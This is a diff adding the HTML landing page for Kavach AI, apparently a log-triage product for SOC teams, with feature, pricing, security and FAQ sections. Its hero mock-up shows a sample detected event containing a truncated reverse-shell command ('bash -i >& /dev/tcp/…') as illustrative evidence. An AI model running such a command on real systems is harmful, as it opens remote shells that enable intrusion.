@@ -1,0 +1,409 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>Kavach AI — The Tier-1 SOC analyst that shows its work</title>
+  <meta name="description" content="Kavach AI turns raw logs into evidence-backed incident reports in minutes. Deterministic detections, MITRE ATT&CK mapping, human approval. Built for MSSPs and SMB security teams." />
+  <link rel="stylesheet" href="/styles.css" />
+</head>
+<body>
+  <a class="skip-link" href="#main">Skip to content</a>
+
+  <header class="nav" id="top">
+    <div class="container nav-inner">
+      <a class="brand" href="/">
+        <span class="logo">K</span>
+        <span>Kavach <span class="accent">AI</span></span>
+      </a>
+      <button class="nav-toggle" id="nav-toggle" aria-label="Toggle navigation" aria-expanded="false" type="button">
+        <span></span><span></span><span></span>
+      </button>
+      <nav class="nav-links" id="nav-links">
+        <a href="#product">Product</a>
+        <a href="#how">How it works</a>
+        <a href="#pricing">Pricing</a>
+        <a href="#security">Security</a>
+        <a href="#faq">FAQ</a>
+        <a href="/app/" class="nav-signin">Sign in</a>
+        <a href="/app/?signup=1" class="btn primary small">Start free pilot</a>
+      </nav>
+    </div>
+  </header>
+
+  <main id="main">
+    <!-- HERO -->
+    <section class="hero">
+      <div class="container hero-grid">
+        <div class="hero-copy">
+          <div class="eyebrow">For MSSPs &amp; SMB security teams</div>
+          <h1>Your Tier-1 SOC analyst that <span class="accent">shows its work.</span></h1>
+          <p class="lead">
+            Kavach AI turns raw logs into evidence-backed incident reports in minutes — deterministic detections,
+            MITRE ATT&amp;CK mapping, recommended actions and human approval. No SIEM project. No black-box AI guessing.
+          </p>
+          <div class="hero-cta">
+            <a class="btn primary" href="/app/?signup=1">Create free pilot workspace</a>
+            <a class="btn" href="#demo">Book a 20-min demo</a>
+          </div>
+          <ul class="hero-trust">
+            <li>Deterministic detections</li>
+            <li>No credit card required</li>
+            <li>Zero external calls in deterministic mode</li>
+          </ul>
+        </div>
+
+        <div class="hero-visual" aria-hidden="true">
+          <div class="mock-window">
+            <div class="mock-bar"><span class="dot red"></span><span class="dot amber"></span><span class="dot green"></span><span class="mock-title">Kavach AI · Incident #8f3c</span></div>
+            <div class="mock-body">
+              <div class="mock-row">
+                <span class="pill crit">Critical</span>
+                <span class="pill amber">pending approval</span>
+                <span class="mock-risk">Risk 100/100 · Confidence 95%</span>
+              </div>
+              <div class="mock-title-row">Successful Login After Brute Force (+7 more detections)</div>
+              <div class="mock-sub">web-01 · 185.220.101.45 · 18 evidence events · Client: Acme Finance</div>
+              <div class="mock-timeline">
+                <div><span>15:02:01</span><b>failed_login</b> root · 185.220.101.45</div>
+                <div><span>15:03:19</span><b>failed_login</b> deploy · 185.220.101.45</div>
+                <div><span>15:04:40</span><b class="warn">successful_login</b> deploy · 185.220.101.45</div>
+                <div><span>15:05:00</span><b class="crit-text">command_execution</b> bash -i &gt;&amp; /dev/tcp/…</div>
+              </div>
+              <div class="mock-tags">
+                <span>T1110.001</span><span>T1078</span><span>T1595.002</span><span>T1190</span><span>T1059.004</span><span>T1003</span>
+              </div>
+              <div class="mock-actions">
+                <span class="mock-btn primary">Approve response</span>
+                <span class="mock-btn">Reject</span>
+                <span class="mock-btn">PDF</span>
+              </div>
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- STATS STRIP -->
+    <section class="stats-strip">
+      <div class="container stats-grid">
+        <div><strong>13</strong><span>deterministic rules</span></div>
+        <div><strong>12</strong><span>MITRE ATT&amp;CK techniques</span></div>
+        <div><strong>8</strong><span>log sources &amp; connectors</span></div>
+        <div><strong>&lt;60s</strong><span>log upload to incident report</span></div>
+      </div>
+    </section>
+
+    <!-- PROBLEM -->
+    <section class="section" id="problem">
+      <div class="container">
+        <div class="section-head">
+          <div class="eyebrow">The problem</div>
+          <h2>Tier-1 triage is expensive, repetitive and hard to trust.</h2>
+        </div>
+        <div class="grid-3">
+          <article class="card">
+            <h3>Analysts cost too much for repetitive work</h3>
+            <p>L1 analysts spend their day reading logs, correlating events and writing client-ready reports. An L1 seat costs ₹5–10 lakh/year in India and $70–100k/year in the US.</p>
+          </article>
+          <article class="card">
+            <h3>“The AI said benign” is not defensible</h3>
+            <p>After an incident, every alert needs an answer someone can stand behind. Black-box AI scores don't give auditors, clients or insurers the evidence they ask for.</p>
+          </article>
+          <article class="card">
+            <h3>Enterprise AI SOC tools are out of reach</h3>
+            <p>5–50 analyst MSSPs and SMB teams need leverage today — not a six-figure enterprise suite and an eight-week integration project.</p>
+          </article>
+        </div>
+      </div>
+    </section>
+
+    <!-- PRODUCT -->
+    <section class="section alt" id="product">
+      <div class="container">
+        <div class="section-head">
+          <div class="eyebrow">The product</div>
+          <h2>Rules decide. AI writes. Analysts approve.</h2>
+          <p class="section-sub">Kavach AI is an evidence-first Tier-1 SOC analyst. Detections are deterministic and testable; the optional AI layer only drafts the narrative.</p>
+        </div>
+        <div class="grid-3 feature-grid">
+          <article class="card feature">
+            <div class="feature-icon">◎</div>
+            <h3>Evidence-linked detections</h3>
+            <p>Every finding maps to the exact raw log lines that triggered it, with MITRE ATT&amp;CK technique, severity and confidence.</p>
+          </article>
+          <article class="card feature">
+            <div class="feature-icon">▤</div>
+            <h3>Investigation-ready reports</h3>
+            <p>Executive summary, attack timeline, threat intelligence, MITRE mapping and step-by-step playbook actions — exportable as PDF or a branded share link.</p>
+          </article>
+          <article class="card feature">
+            <div class="feature-icon">✓</div>
+            <h3>Human-in-the-loop approval</h3>
+            <p>Medium+ incidents wait for an analyst's approve/reject with notes. Every decision is written into the report and the audit log.</p>
+          </article>
+          <article class="card feature">
+            <div class="feature-icon">⌂</div>
+            <h3>Built for MSSPs</h3>
+            <p>Multi-tenant workspaces with end-client sub-accounts: scope incidents per client, brand reports per client, filter and report per client.</p>
+          </article>
+          <article class="card feature">
+            <div class="feature-icon">⚙</div>
+            <h3>Tunable without code</h3>
+            <p>Allowlist known-benign noise with suppressions and add your own YAML detection rules — validated before they go live.</p>
+          </article>
+          <article class="card feature">
+            <div class="feature-icon">↗</div>
+            <h3>Alerts where you work</h3>
+            <p>Push new incidents to Slack, Microsoft Teams, a generic webhook or email. Ingest logs via API, syslog, Wazuh, Elastic or JSON.</p>
+          </article>
+        </div>
+      </div>
+    </section>
+
+    <!-- HOW IT WORKS -->
+    <section class="section" id="how">
+      <div class="container">
+        <div class="section-head">
+          <div class="eyebrow">How it works</div>
+          <h2>From raw logs to a defensible incident in four steps.</h2>
+        </div>
+        <div class="grid-4 steps">
+          <div class="step">
+            <div class="step-num">1</div>
+            <h3>Connect logs</h3>
+            <p>Upload SSH auth.log, Apache/Nginx access logs, bash history or JSON — or push via API, syslog, Wazuh, Elastic, Windows Event Log or CloudTrail.</p>
+          </div>
+          <div class="step">
+            <div class="step-num">2</div>
+            <h3>Detect &amp; correlate</h3>
+            <p>Deterministic rules evaluate every event, correlate findings by attacker IP or host, and attach the triggering evidence.</p>
+          </div>
+          <div class="step">
+            <div class="step-num">3</div>
+            <h3>Enrich &amp; explain</h3>
+            <p>IP reputation (public IPs only), playbooks and a complete Markdown report are generated. An optional AI draft adds an executive summary.</p>
+          </div>
+          <div class="step">
+            <div class="step-num">4</div>
+            <h3>Decide &amp; share</h3>
+            <p>An analyst approves or rejects the response with notes. Download the PDF, share an expiring read-only link, or notify Slack/Teams/email.</p>
+          </div>
+        </div>
+
+        <div class="guarantees">
+          <div class="guarantee"><strong>Prompt-injection hardened</strong><span>Log data is treated as untrusted and can never suppress a detection or change an incident.</span></div>
+          <div class="guarantee"><strong>Works without an LLM key</strong><span>Deterministic mode produces complete reports with zero external calls. Add a key only if you want the AI draft.</span></div>
+          <div class="guarantee"><strong>Private IPs never leave</strong><span>Reserved and private addresses are never sent to third-party intelligence services.</span></div>
+        </div>
+      </div>
+    </section>
+
+    <!-- PRICING -->
+    <section class="section alt" id="pricing">
+      <div class="container">
+        <div class="section-head">
+          <div class="eyebrow">Pricing</div>
+          <h2>Priced for MSSPs and SMBs — not enterprise budgets.</h2>
+          <p class="section-sub">Per analyst seat, pooled incident volume, cancel monthly. Annual plans get 2 months free.</p>
+        </div>
+        <div class="pricing-grid">
+          <article class="price-card">
+            <h3>Design partner pilot</h3>
+            <div class="price"><span class="free">Free</span><span class="per">8 weeks</span></div>
+            <p class="price-sub">First 5 partners only</p>
+            <ul>
+              <li>Up to 3 analysts</li>
+              <li>200 incidents / month inclu.</li>
+              <li>Onboarding call + weekly review</li>
+              <li>Case-study partnership</li>
+            </ul>
+            <a class="btn" href="/app/?signup=1">Start pilot</a>
+          </article>
+
+          <article class="price-card featured">
+            <div class="ribbon">Most popular</div>
+            <h3>Growth</h3>
+            <div class="price"><span>₹24,999</span><span class="per">/ analyst / month</span></div>
+            <p class="price-sub">$299 per analyst / month</p>
+            <ul>
+              <li>2,500 incidents / month pooled</li>
+              <li>Up to 10 seats</li>
+              <li>All 13 rules + MITRE mapping</li>
+              <li>Client sub-accounts, PDF &amp; share links</li>
+              <li>Slack / Teams / webhook / email alerts</li>
+              <li>Suppressions + custom YAML rules</li>
+              <li>API: JSON, syslog, Wazuh, Elastic</li>
+            </ul>
+            <a class="btn primary" href="/app/?signup=1">Start free pilot</a>
+          </article>
+
+          <article class="price-card">
+            <h3>Scale</h3>
+            <div class="price"><span>₹41,999</span><span class="per">/ analyst / month</span></div>
+            <p class="price-sub">$499 per analyst / month</p>
+            <ul>
+              <li>10,000 incidents / month pooled</li>
+              <li>Up to 50 seats</li>
+              <li>Everything in Growth</li>
+              <li>Priority support</li>
+              <li>SSO &amp; BYOC roadmap access</li>
+            </ul>
+            <a class="btn" href="#demo">Talk to sales</a>
+          </article>
+
+          <article class="price-card">
+            <h3>Enterprise / MSSP</h3>
+            <div class="price"><span>from ₹2,15,000</span><span class="per">/ month</span></div>
+            <p class="price-sub">from $2,500 per month</p>
+            <ul>
+              <li>Up to 100,000 incidents / month</li>
+              <li>Up to 500 seats</li>
+              <li>Self-hosted / BYOC option</li>
+              <li>SLA, DPA, dedicated onboarding</li>
+              <li>Custom connectors</li>
+            </ul>
+            <a class="btn" href="#demo">Book a call</a>
+          </article>
+        </div>
+        <p class="pricing-note">Pilot: ₹24,999 / $299 for 8 weeks, credited to your first paid month. Overage ₹2.5 / $0.03 per incident. Custom connectors from ₹75,000 one-time.</p>
+      </div>
+    </section>
+
+    <!-- SECURITY -->
+    <section class="section" id="security">
+      <div class="container two-col">
+        <div>
+          <div class="eyebrow">Security &amp; trust</div>
+          <h2>Built like a security product, because it is one.</h2>
+          <p class="section-sub">You are trusting us with security telemetry. Kavach is engineered so nothing leaves your workspace unless you choose it.</p>
+          <a class="btn" href="#demo">Request our security overview</a>
+        </div>
+        <ul class="check-list">
+          <li><strong>Tenant isolation on every query.</strong> Cross-tenant access returns 404; every tenant table carries an organisation scope.</li>
+          <li><strong>Deterministic mode = zero external calls.</strong> No LLM key configured means no logs leave the platform. AbuseIPDB lookups are optional, cached, and skip private/reserved IPs.</li>
+          <li><strong>Prompt-injection hardened AI.</strong> Logs are sanitised, truncated, JSON-encoded and treated as untrusted. The AI has no tools and cannot create, close or approve incidents.</li>
+          <li><strong>Auth done properly.</strong> PBKDF2 password hashing, expiring JWT sessions, hashed API keys, owner/analyst/viewer roles, rate-limited auth.</li>
+          <li><strong>Audit everything.</strong> Signups, logins, ingest, incident creation, approvals/rejections, sharing, rule changes — all recorded.</li>
+          <li><strong>Hardened console.</strong> Strict Content-Security-Policy, no external scripts, HTML-escaped Markdown, expiring &amp; revocable share links.</li>
+        </ul>
+      </div>
+    </section>
+
+    <!-- FAQ -->
+    <section class="section alt" id="faq">
+      <div class="container narrow">
+        <div class="section-head">
+          <div class="eyebrow">FAQ</div>
+          <h2>Questions buyers actually ask.</h2>
+        </div>
+        <details>
+          <summary>How is this different from Microsoft Security Copilot or other AI SOC tools?</summary>
+          <p>Those tools help inside their own ecosystems and are priced for enterprise seats. Kavach is evidence-first: deterministic rules detect, every finding links to raw events, and the AI only drafts the narrative. It sits on top of logs you already have and starts at ₹24,999 / $299 per analyst seat.</p>
+        </details>
+        <details>
+          <summary>Do you send our logs to an AI provider?</summary>
+          <p>Only if you choose to enable the optional AI analyst draft by configuring an LLM key. Without a key, deterministic mode makes zero external calls. When enabled, only sanitised, truncated event excerpts are sent — never raw log dumps — and private/reserved IPs are never sent to third-party intelligence services.</p>
+        </details>
+        <details>
+          <summary>What logs can you ingest?</summary>
+          <p>SSH auth.log, Apache/Nginx access logs, bash history, Windows Event Logs and Sysmon (JSON), AWS CloudTrail, Elastic/ECS documents, Wazuh alerts and generic JSON logs — via file upload, API key, syslog webhook, Wazuh or Elastic endpoints.</p>
+        </details>
+        <details>
+          <summary>How accurate is the detection?</summary>
+          <p>Detections are deterministic and covered by an automated test suite and a labeled evaluation set (13/13 cases, 100% technique recall, 0 benign false positives). In a pilot we measure exactly what matters: how many incidents the engine catches, and whether analysts rate the reports useful.</p>
+        </details>
+        <details>
+          <summary>Can we run it inside our own cloud?</summary>
+          <p>Yes — self-hosted/BYOC deployment (your AWS account, your Postgres) is available for Scale and Enterprise plans. The app ships as a single container with Docker Compose and a Postgres database.</p>
+        </details>
+        <details>
+          <summary>How long does onboarding take?</summary>
+          <p>Minutes for uploads or a single API call. For a pilot we run a 30-minute kickoff, map one log source, and deliver the first reports the same day. Custom connectors are available as a paid add-on.</p>
+        </details>
+      </div>
+    </section>
+
+    <!-- DEMO FORM -->
+    <section class="section" id="demo">
+      <div class="container demo-grid">
+        <div>
+          <div class="eyebrow">Book a demo</div>
+          <h2>See it on your logs in 20 minutes.</h2>
+          <p class="section-sub">Tell us where you are today. We will show Kavach on a sample incident, answer security questions, and set up a free pilot workspace if it's a fit.</p>
+          <ul class="check-list compact">
+            <li>No slides-only demo — we run live incidents</li>
+            <li>Bring a sanitised log sample if you want a same-day report</li>
+            <li>Pilot success measured against your own metrics</li>
+          </ul>
+        </div>
+        <form class="demo-form card" id="demo-form" novalidate>
+          <div class="form-row">
+            <label>Name <span>*</span>
+              <input id="lead-name" type="text" maxlength="120" autocomplete="name" required />
+            </label>
+            <label>Work email <span>*</span>
+              <input id="lead-email" type="email" maxlength="255" autocomplete="email" required />
+            </label>
+          </div>
+          <div class="form-row">
+            <label>Company
+              <input id="lead-company" type="text" maxlength="160" autocomplete="organization" />
+            </label>
+            <label>Role
+              <input id="lead-role" type="text" maxlength="120" placeholder="e.g. MSSP founder, CISO" />
+            </label>
+          </div>
+          <label>What are you trying to solve?
+            <textarea id="lead-message" rows="4" maxlength="2000" placeholder="We run a 12-analyst SOC for 40 SMB clients..."></textarea>
+          </label>
+          <button class="btn primary wide" type="submit" id="lead-submit">Request a demo</button>
+          <p class="form-msg" id="lead-msg" role="status"></p>
+          <p class="form-note">Already convinced? <a href="/app/?signup=1">Create a free pilot workspace</a> — no call needed.</p>
+        </form>
+      </div>
+    </section>
+
+    <!-- FINAL CTA -->
+    <section class="final-cta">
+      <div class="container">
+        <h2>Every SMB and MSSP deserves a Tier-1 analyst that shows its work.</h2>
+        <div class="hero-cta center">
+          <a class="btn primary" href="/app/?signup=1">Create free pilot workspace</a>
+          <a class="btn" href="#demo">Book a demo</a>
+        </div>
+      </div>
+    </section>
+  </main>
+
+  <footer class="footer">
+    <div class="container footer-grid">
+      <div>
+        <a class="brand" href="/"><span class="logo">K</span><span>Kavach <span class="accent">AI</span></span></a>
+        <p class="footer-tag">Evidence-first AI Tier-1 SOC analyst for MSSPs and SMBs.</p>
+      </div>
+      <div class="footer-col">
+        <h4>Product</h4>
+        <a href="#product">Features</a>
+        <a href="#how">How it works</a>
+        <a href="#pricing">Pricing</a>
+        <a href="#security">Security</a>
+      </div>
+      <div class="footer-col">
+        <h4>Get started</h4>
+        <a href="/app/?signup=1">Create workspace</a>
+        <a href="/app/">Sign in</a>
+        <a href="#demo">Book a demo</a>
+      </div>
+      <div class="footer-col">
+        <h4>Company</h4>
+        <span>India · AWS ap-south-1</span>
+        <span>DPDP-ready architecture</span>
+        <span>© 2026 Kavach AI</span>
+      </div>
+    </div>
+  </footer>
+
+  <script src="/site.js"></script>
+</body>
+</html>
